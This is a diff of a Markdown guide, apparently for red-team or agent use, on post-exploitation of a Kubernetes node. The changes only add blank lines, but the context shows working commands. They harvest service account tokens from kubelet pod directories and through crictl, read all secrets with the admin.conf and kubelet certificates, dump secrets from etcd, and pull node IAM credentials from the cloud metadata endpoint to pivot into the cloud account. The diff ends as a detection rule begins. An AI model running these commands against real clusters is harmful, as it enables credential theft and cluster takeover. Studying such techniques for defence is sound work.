@@ -26,12 +26,14 @@ cat /var/lib/kubelet/config.yaml; cat /var/lib/kubelet/kubeconfig
 
 Each pod on the node has its SA token on the host filesystem under the kubelet pods dir. Mining them
 gives you the union of all those SAs' permissions:
+
 ```bash
 find /var/lib/kubelet/pods -path '*/kubernetes.io/serviceaccount/token' 2>/dev/null \
   | while read t; do echo "== $t"; cat "$t"; echo; done
 # or via the runtime: exec into each container and read its token
 for c in $(crictl ps -q); do crictl exec "$c" cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null; done
 ```
+
 Test each token with `kubectl auth can-i --list` (see k8s-rbac-escalation.md) — one of them frequently
 maps to a controller/operator SA with cluster-wide rights.
 
@@ -40,6 +42,7 @@ maps to a controller/operator SA with cluster-wide rights.
 The kubelet client cert lets you act as the node. The Node Authorizer normally restricts a node to its
 own pods' secrets, but combined with stolen tokens or a misconfigured authorizer it reads secrets of
 pods scheduled there — and on a **control-plane** node, `/etc/kubernetes/admin.conf` is cluster-admin:
+
 ```bash
 KUBECONFIG=/etc/kubernetes/admin.conf kubectl get secrets -A          # control-plane node => game over
 # worker node: use the kubelet cert
@@ -52,6 +55,7 @@ kubectl --client-certificate=/var/lib/kubelet/pki/kubelet-client-current.pem \
 
 etcd is the cluster's source of truth — every Secret, token, and config in plaintext (unless
 encryption-at-rest is enabled):
+
 ```bash
 export ETCDCTL_API=3
 etcdctl --endpoints=https://127.0.0.1:2379 \
@@ -65,6 +69,7 @@ etcdctl --endpoints=https://127.0.0.1:2379 \
 
 On EKS/GKE/AKS the node carries an instance/role identity reachable on the metadata endpoint. Host
 root (or hostNetwork) reaches IMDS even when pods are normally blocked:
+
 ```bash
 # AWS (IMDSv2):
 TOK=$(curl -s -X PUT http://169.254.169.254/latest/api/token \
@@ -78,6 +83,7 @@ curl -s -H "X-aws-ec2-metadata-token: $TOK" \
 # Azure: curl -s -H Metadata:true \
 #   'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2021-02-01&resource=https://management.azure.com/'
 ```
+
 The node's IAM role often allows pulling from ECR, reading SSM params, assuming other roles, or
 describing/launching EC2 — pivot to the cloud account (hand off to the cloud-security skill).
 
@@ -91,6 +97,7 @@ describing/launching EC2 — pivot to the cloud account (hand off to the cloud-s
 ## Detection
 
 **API-server audit / cloud trail:**
+
 ```yaml
 title: Mass Secret Enumeration or Node-Identity Abuse
 logsource: { product: kubernetes, service: audit }
